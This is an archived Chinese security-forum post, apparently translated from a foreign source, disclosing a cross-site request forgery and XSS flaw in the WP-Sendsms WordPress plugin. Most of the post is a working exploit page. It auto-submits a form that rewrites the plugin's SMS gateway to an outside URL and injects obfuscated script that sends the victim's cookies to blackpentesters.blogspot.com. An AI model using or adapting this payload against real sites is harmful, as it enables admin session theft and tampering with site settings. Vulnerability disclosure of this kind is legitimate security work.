@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>发个WP-Sendsms的XXS漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>发个WP-Sendsms的XXS漏洞</h1>
+
+<div class="meta">
+
+作者：wxcad
+
+<br>
+
+发布时间：2013-06-12 11:14:23
+
+<br>
+
+浏览：3860
+
+&nbsp;&nbsp;
+
+评论：3
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">发个WP-Sendsms的XXS漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-12 11:14:23</span>
+<span class="meta_comments"><a href="articles-23122.html#comments">3</a></span>
+                        <span class="meta_author"><a href="members-profile-5740.html" title="wxcad" rel="author" class="article-meta-data"><i class="fa fa-user"></i>wxcad</a></span>
+                        <span class="meta_eyes">3860</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">从国外网站译下来的，大家看看哈。<br>
+<br>
+WP-Sendsms是一款wordpress 的发送短信的插件，插件有自己的配置页面，可以配置sms的网关。<br>
+这个XXS漏洞允许你通过跨站请求漏洞触发来修改网关配置。<br>
+<br>
+XSS地址<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fwordpress-3.5.1%2Fwordpress%2Fwp-admin%2Fadmin.php%3Fpage%3Dsms" target="_blank">http://127.0.0.1/wordpress-3.5.1/wordpress/wp-admin/admin.php?page=sms</a><br>
+<br>
+攻击代码如下：<div id="code0"><pre><code>&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;script type="text/javascript" language="javascript"&gt;<br>
+function submitform()<br>
+{<br>
+&nbsp; &nbsp; document.getElementById('myForm').submit();<br>
+}<br>
+&lt;/script&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;form name="myForm" action="http://127.0.0.1/wordpress-3.5.1/wordpress/wp-admin/admin.php?page=sms" method="post"&gt;<br>
+&nbsp;&nbsp;<br>
+&lt;textarea name="wpsms_api1" id="wpsms_api1" class="regular-text" cols="100" rows="5"&gt;http://blackpentesters.blogspot.com/smsapi.php?username=yourusername&amp;password=yourpassword&amp;mobile=[Mobile]&amp;sms=[TextMessage]&amp;senderid=[SenderID]&lt;/textarea&gt;<br>
+&nbsp;&nbsp;<br>
+&lt;input type="text" name="sender_id" id="sender_id" value="eXpl0i13r"&gt;<br>
+&lt;input type="checkbox" name="remove_bad_words" id="remove_bad_words" checked="checked" value="1"&gt; <br>
+&nbsp;&nbsp;<br>
+# Below Field Contains XSS Payload for sending Cookies to attacker website :<br>
+# In my case this will redirect you to http://blackpentesters.blogspot.com+cookies<br>
+&nbsp;&nbsp;<br>
+&lt;input type="text" name="maximum_characters" class="maximum_characters" id="maximum_characters" value=""&gt;&lt;script&gt;location=String.fromCharCode(104)+String.fromCharCode(116)+String.fromCharCode(116)+String.fromCharCode(112)+String.fromCharCode(58)+String.fromCharCode(47)+String.fromCharCode(47)+String.fromCharCode(98)+String.fromCharCode(108)+String.fromCharCode(97)+String.fromCharCode(99)+String.fromCharCode(107)+String.fromCharCode(112)+String.fromCharCode(101)+String.fromCharCode(110)+String.fromCharCode(116)+String.fromCharCode(101)+String.fromCharCode(115)+String.fromCharCode(116)+String.fromCharCode(101)+String.fromCharCode(114)+String.fromCharCode(115)+String.fromCharCode(46)+String.fromCharCode(98)+String.fromCharCode(108)+String.fromCharCode(111)+String.fromCharCode(103)+String.fromCharCode(115)+String.fromCharCode(112)+String.fromCharCode(111)+String.fromCharCode(116)+String.fromCharCode(46)+String.fromCharCode(99)+String.fromCharCode(111)+String.fromCharCode(109)+String.fromCharCode(47)+String.fromCharCode(63)+document.cookie&lt;/script&gt;"&gt;<br>
+&nbsp;&nbsp;<br>
+&lt;input type="checkbox" name="captcha" id="captcha" checked="checked" value="1"&gt;&nbsp;&nbsp;<br>
+&lt;input type="text" name="captcha_width" class="captcha_option_input" value="" id="acpro_inp4"&gt;<br>
+&lt;input type="text" name="captcha_height" class="captcha_option_input" value="" id="acpro_inp5"&gt;<br>
+&lt;input type="text" name="captcha_characters" class="captcha_option_input" value="4" id="acpro_inp6"&gt;<br>
+&lt;input type="checkbox" name="confirm_page" id="confirm_page" checked="checked" value="1"&gt; <br>
+&lt;input type="checkbox" name="allow_without_login" id="allow_without_login" checked="checked" value="1"&gt; <br>
+&lt;input type="checkbox" name="custom_response" id="custom_response" value="1"&gt;<br>
+&lt;textarea name="custom_response_text" cols="100" rows="5"&gt;&lt;/textarea&gt;<br>
+&lt;input type="hidden" name="settings_submit" value="true"&gt;<br>
+&lt;input type="submit" value="Update Settings" class="button-primary"&gt;<br>
+&lt;/form&gt;<br>
+&nbsp;&nbsp;<br>
+&lt;script type="text/javascript" language="javascript"&gt;<br>
+document.myForm.submit()<br>
+&lt;/script&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5740.html"><span>wxcad</span></a><span class="posts">15篇文章</span><span class="posts">207篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
